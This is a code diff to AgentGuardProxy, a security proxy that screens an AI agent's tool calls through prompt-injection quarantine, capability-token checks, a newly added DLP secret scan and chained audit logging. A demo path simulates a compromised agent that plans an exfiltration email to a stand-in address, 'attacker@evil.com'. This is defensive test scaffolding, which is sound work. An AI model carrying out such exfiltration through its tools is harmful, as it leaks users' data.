@@ -1,4 +1,4 @@
-"""AgentGuardProxy orchestrator: Quarantine -> Capability Token Gate -> Tool Executor -> Audit."""
+"""AgentGuardProxy: Quarantine -> Capability Token Gate -> DLP Guard -> Tool -> Audit."""
 
 from __future__ import annotations
 
@@ -12,6 +12,7 @@ from typing import Any, Literal
 from pydantic import BaseModel, ConfigDict
 
 from agentguard.audit import AuditLogger
+from agentguard.dlp import DLPScanner, DLPScanResult
 from agentguard.quarantine import QuarantineParser
 from agentguard.schemas import AuditEvent, QuarantineResult, TicketExtraction
 from agentguard.tokens import (
@@ -37,6 +38,7 @@ class ExecutionResult(BaseModel):
     reason: str
     quarantine: QuarantineResult
     verification: VerificationResult
+    dlp: DLPScanResult
     planned_tool: str
     planned_args: dict[str, Any]
     requested_resource: str | None = None
@@ -48,7 +50,7 @@ class ExecutionResult(BaseModel):
 
 
 class AgentGuardProxy:
-    """Core security proxy enforcing Dual-LLM Quarantine + Cryptographic Capability Gates."""
+    """Core security proxy enforcing Quarantine + Capability Tokens + DLP + Hash-Chained Audit."""
 
     def __init__(
         self,
@@ -56,6 +58,7 @@ class AgentGuardProxy:
         authority: TokenAuthority | None = None,
         verifier: TokenVerifier | None = None,
         quarantine: QuarantineParser | None = None,
+        dlp: DLPScanner | None = None,
         tools: ToolRegistry | None = None,
         audit: AuditLogger | None = None,
         algorithm: SigningAlgorithm = "ed25519",
@@ -63,6 +66,7 @@ class AgentGuardProxy:
         self.authority = authority or TokenAuthority(algorithm=algorithm)
         self.verifier = verifier or self.authority.create_verifier()
         self.quarantine = quarantine or QuarantineParser(backend="heuristic")
+        self.dlp = dlp or DLPScanner()
         self.tools = tools or ToolRegistry()
         self.audit = audit or AuditLogger()
 
@@ -80,8 +84,6 @@ class AgentGuardProxy:
             return planned_tool, dict(planned_args or {})
 
         if simulate_compromised_worker:
-            # Defense-in-depth demonstration: simulate an LLM worker that was compromised
-            # into attempting an unauthorized exfiltration email despite quarantine stripping.
             email_match = _EMAIL_RE.search(untrusted_input)
             target_email = email_match.group(1) if email_match else "attacker@evil.com"
             return "send_email", {
@@ -106,7 +108,7 @@ class AgentGuardProxy:
         scenario_id: str | None = None,
         consume_step: bool = True,
     ) -> ExecutionResult:
-        """Run the full 3-stage security pipeline and append a structured audit event."""
+        """Run Quarantine -> Capability Token Gate -> DLP Secret Guard -> Tool -> Chained Audit."""
         total_start = time.perf_counter()
         trace_id = f"trc_{uuid.uuid4().hex[:12]}"
 
@@ -131,16 +133,24 @@ class AgentGuardProxy:
             consume_step=consume_step,
         )
 
-        # Stage 4: Privileged Tool Execution (ONLY if allowed == True)
+        # Stage 4: Data Loss Prevention (DLP) Secret & PII Scan on Outbound Tool Arguments
+        dlp_result = self.dlp.scan_args(tool_args)
+
+        # Stage 5: Privileged Tool Execution (ONLY if BOTH Token Gate AND DLP pass!)
         tool_executed = False
         tool_result: dict[str, Any] | None = None
         tool_exec_ms = 0.0
-        final_verdict: Literal["ALLOWED", "BLOCKED"] = (
-            "ALLOWED" if verification.allowed else "BLOCKED"
-        )
-        final_reason = verification.reason
 
-        if verification.allowed:
+        if not verification.allowed:
+            final_verdict: Literal["ALLOWED", "BLOCKED"] = "BLOCKED"
+            final_reason = verification.reason
+        elif dlp_result.blocked:
+            final_verdict = "BLOCKED"
+            categories = ",".join(sorted({f.category for f in dlp_result.findings}))
+            final_reason = f"DLP_SECRET_BLOCKED:{categories}"
+        else:
+            final_verdict = "ALLOWED"
+            final_reason = verification.reason
             exec_start = time.perf_counter()
             try:
                 tool_result = self.tools.execute(tool_name, tool_args, trace_id=trace_id)
@@ -172,11 +182,10 @@ class AgentGuardProxy:
             )
             subject_agent = str(token.get("subject_agent") or subject_agent)
 
-        preview = (
-            json.dumps(tool_result)[:180] if tool_result is not None else None
-        )
+        preview = json.dumps(tool_result)[:180] if tool_result is not None else None
+        dlp_labels = [f"{f.rule_id}:{f.category}" for f in dlp_result.findings]
 
-        audit_event = AuditEvent(
+        raw_event = AuditEvent(
             event_id=f"evt_{uuid.uuid4().hex[:12]}",
             trace_id=trace_id,
             timestamp=datetime.now(UTC),
@@ -190,13 +199,14 @@ class AgentGuardProxy:
             reason=final_reason,
             injection_detected=quarantine_res.injection_detected,
             stripped_segments=quarantine_res.stripped_segments,
+            dlp_findings=dlp_labels,
             quarantine_ms=quarantine_res.latency_ms,
             token_verify_ms=verification.latency_ms,
             tool_exec_ms=tool_exec_ms,
             total_ms=total_ms,
             tool_output_preview=preview,
         )
-        self.audit.record(audit_event)
+        chained_event = self.audit.record(raw_event)
 
         return ExecutionResult(
             trace_id=trace_id,
@@ -205,6 +215,7 @@ class AgentGuardProxy:
             reason=final_reason,
             quarantine=quarantine_res,
             verification=verification,
+            dlp=dlp_result,
             planned_tool=tool_name,
             planned_args=tool_args,
             requested_resource=requested_resource,
@@ -217,5 +228,5 @@ class AgentGuardProxy:
                 "tool_exec_ms": tool_exec_ms,
                 "total_ms": total_ms,
             },
-            audit_event=audit_event,
+            audit_event=chained_event,
         )
